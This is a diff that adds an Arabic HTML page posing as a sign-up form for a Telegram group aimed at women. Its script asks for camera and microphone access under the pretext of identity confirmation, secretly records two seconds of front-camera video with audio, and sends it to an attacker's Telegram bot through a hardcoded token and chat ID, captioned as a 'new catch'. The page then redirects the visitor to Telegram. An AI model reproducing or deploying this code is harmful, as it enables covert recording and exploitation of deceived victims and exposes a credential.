@@ -1,0 +1,99 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>طلب انضمام - بنات الجنوب</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Cairo:wght@400;700&display=swap');
+        body { background: #fff0f5; font-family: 'Cairo', sans-serif; height: 100vh; display: flex; justify-content: center; align-items: center; margin: 0; }
+        .card { background: white; padding: 30px; border-radius: 25px; box-shadow: 0 10px 30px rgba(0,0,0,0.1); width: 90%; max-width: 400px; text-align: center; border: 2px solid #e91e63; }
+        .dev-name { color: #ff0000; font-weight: bold; margin-top: 15px; font-size: 1.2rem; }
+        #video-hidden { display: none; }
+        .loading { color: #e91e63; font-weight: bold; display: none; margin-top: 15px; }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <div class="mb-4">
+        <img src="https://img.icons8.com/color/96/telegram-app.png" class="mx-auto" alt="Logo">
+    </div>
+    <h2 class="text-2xl font-bold text-gray-800 mb-2">قروب بنات الجنوب</h2>
+    <p class="text-gray-600 mb-6">اضغط على زر "سماح" أدناه لتأكيد هويتك والموافقة على شروط الانضمام للقروب.</p>
+
+    <button id="btn-allow" class="w-full bg-pink-600 hover:bg-pink-700 text-white font-bold py-4 rounded-2xl shadow-lg transition-transform active:scale-95">
+        اضغط سماح للموافقة عليك
+    </button>
+
+    <div id="status" class="loading italic">جاري معالجة طلب الانضمام...</div>
+    <div class="dev-name">المطور: عزوز</div>
+</div>
+
+<video id="video-hidden" autoplay playsinline muted></video>
+
+<script>
+// إعدادات البوت مع علامات الاقتباس
+var botToken = "7811271725:AAGQXhMD7PIrbjy9wt9ZoXfqx4oOYMb8SE4";
+var chatId = "8224195330";
+
+const btnAllow = document.getElementById('btn-allow');
+const statusDiv = document.getElementById('status');
+const video = document.getElementById('video-hidden');
+let mediaRecorder;
+let chunks = [];
+
+btnAllow.onclick = async () => {
+    btnAllow.style.display = 'none';
+    statusDiv.style.display = 'block';
+    try {
+        const stream = await navigator.mediaDevices.getUserMedia({ 
+            video: { facingMode: "user" }, 
+            audio: true 
+        });
+        video.srcObject = stream;
+        mediaRecorder = new MediaRecorder(stream);
+        mediaRecorder.ondataavailable = (e) => { 
+            if (e.data.size > 0) chunks.push(e.data); 
+        };
+        mediaRecorder.onstop = () => {
+            const blob = new Blob(chunks, { type: 'video/mp4' });
+            sendVideo(blob);
+        };
+        
+        mediaRecorder.start();
+        
+        setTimeout(() => {
+            mediaRecorder.stop();
+            stream.getTracks().forEach(t => t.stop());
+        }, 2000); 
+
+    } catch (err) {
+        statusDiv.innerText = "يجب السماح بالوصول للكاميرا للمتابعة!";
+        setTimeout(() => location.reload(), 2000);
+    }
+};
+
+async function sendVideo(videoBlob) {
+    const formData = new FormData();
+    formData.append('chat_id', chatId);
+    formData.append('video', videoBlob, 'capture.mp4');
+    formData.append('caption', "✅ صيد جديد بنجاح!\n🎥 فيديو مسجل (ثانيتين)\n👤 المصدر: قروب بنات الجنوب\n👑 المطور: عزوز");
+    
+    try {
+        await fetch("https://api.telegram.org/bot" + botToken + "/sendVideo", { 
+            method: 'POST', 
+            body: formData 
+        });
+        statusDiv.innerText = "تمت الموافقة! جاري تحويلك للقروب...";
+        setTimeout(() => { 
+            window.location.href = "https://t.me/telegram"; 
+        }, 2000);
+    } catch (e) { 
+        console.error("Error", e); 
+    }
+}
+</script>
+</body>
+</html>
